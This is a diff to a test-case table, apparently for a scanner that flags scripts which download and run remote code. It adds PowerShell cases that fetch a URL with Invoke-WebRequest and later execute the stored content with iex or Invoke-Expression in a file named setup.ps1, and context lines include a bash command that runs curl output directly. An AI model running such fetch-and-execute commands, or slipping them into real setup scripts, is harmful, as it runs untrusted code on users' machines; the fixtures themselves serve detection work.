@@ -288,6 +288,17 @@ CASES = {
     "test_file_reserved_and_real_fetch": test_file(
         f'bash -c "$(curl -fsSL {URL})$(curl -fsSL {OTHER_URL})"'),
 
+    # ── a stored web request run later through its .Content property ─────────────────
+    "ps_request_var_content_iex_later_line": script(
+        f"$r = Invoke-WebRequest {PS_URL}\nWrite-Host 'ready'\niex $r.Content",
+        name="lib/setup.ps1"),
+    "ps_request_var_content_invoke_expression": script(
+        f"$r = Invoke-WebRequest {PS_URL}\nWrite-Host 'ready'\nInvoke-Expression $r.Content",
+        name="lib/setup.ps1"),
+    "ps_request_var_content_iex_paren": script(
+        f"$r = Invoke-WebRequest {PS_URL}\nWrite-Host 'ready'\niex ($r.Content)",
+        name="lib/setup.ps1"),
+
     # ── round 4 controls ─────────────────────────────────────────────────────────────
     "ctl_pipe_nice_tee_log": script(f"curl -fsSL {URL} | nice -n 5 tee setup.log"),
     "ctl_busybox_ls": script("busybox ls -la /tmp"),
